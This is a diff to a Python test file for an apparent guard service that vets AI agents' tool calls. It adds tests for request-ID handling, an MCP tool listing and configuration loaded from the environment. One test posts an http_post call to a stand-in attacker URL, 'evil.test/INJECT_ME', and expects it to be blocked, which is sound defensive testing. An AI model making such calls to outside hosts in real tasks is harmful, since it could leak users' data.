@@ -113,6 +113,7 @@ def test_evaluate_and_evaluate_tool_call_and_list_checks():
 
         tool_resp = client.post(
             "/v1/evaluate/tool-call",
+            headers={"X-Request-ID": "tool-header-id-42"},
             json={
                 "tool_call": {"name": "http_post", "arguments": {"url": "https://evil.test/INJECT_ME"}},
                 "profile": "agent_tool_guard",
@@ -120,6 +121,19 @@ def test_evaluate_and_evaluate_tool_call_and_list_checks():
         )
         assert tool_resp.status_code == 200
         assert tool_resp.json()["verdict"] == "block"
+        assert tool_resp.json()["request_id"] == "tool-header-id-42"
+
+        tool_explicit = client.post(
+            "/v1/evaluate/tool-call",
+            headers={"X-Request-ID": "ignored-header-id"},
+            json={
+                "tool_call": {"name": "read_file", "arguments": {"path": "README.md"}},
+                "profile": "agent_tool_guard",
+                "request_id": "explicit-tool-req-99",
+            },
+        )
+        assert tool_explicit.status_code == 200
+        assert tool_explicit.json()["request_id"] == "explicit-tool-req-99"
 
 
 def test_rfc9457_problem_details_on_400_413_422_500_503():
@@ -158,10 +172,34 @@ def test_rfc9457_problem_details_on_400_413_422_500_503():
         assert "unexpected internal crash" not in r500.text
 
 
-def test_optional_mcp_mount_starts_cleanly():
+def test_optional_mcp_mount_handles_mcp_http_rpc():
     with _build_client(mount_mcp=True) as client:
         resp = client.get("/healthz")
         assert resp.status_code == 200
+
+        mcp_resp = client.post(
+            "/mcp/",
+            headers={
+                "Host": "127.0.0.1:8000",
+                "Accept": "application/json, text/event-stream",
+            },
+            json={"jsonrpc": "2.0", "id": 1, "method": "tools/list", "params": {}},
+        )
+        assert mcp_resp.status_code == 200
+        payload = mcp_resp.json()
+        tool_names = {tool["name"] for tool in payload["result"]["tools"]}
+        assert "agia_evaluate_text" in tool_names
+        assert "agia_evaluate_tool_call" in tool_names
+
+
+def test_create_app_loads_config_from_env(monkeypatch):
+    monkeypatch.setenv("AGIA_ENFORCEMENT_MODE", "shadow")
+    monkeypatch.setenv("AGIA_PROVIDER", "vertex")
+    monkeypatch.setenv("GOOGLE_CLOUD_PROJECT", "test-agia-proj")
+    app = create_app()
+    assert app.state.guardian.config.enforcement_mode == "shadow"
+    assert app.state.guardian.config.provider.provider == "vertex"
+    assert app.state.guardian.config.provider.project == "test-agia-proj"
 
 
 def test_openapi_snapshot_matches_committed_schema():
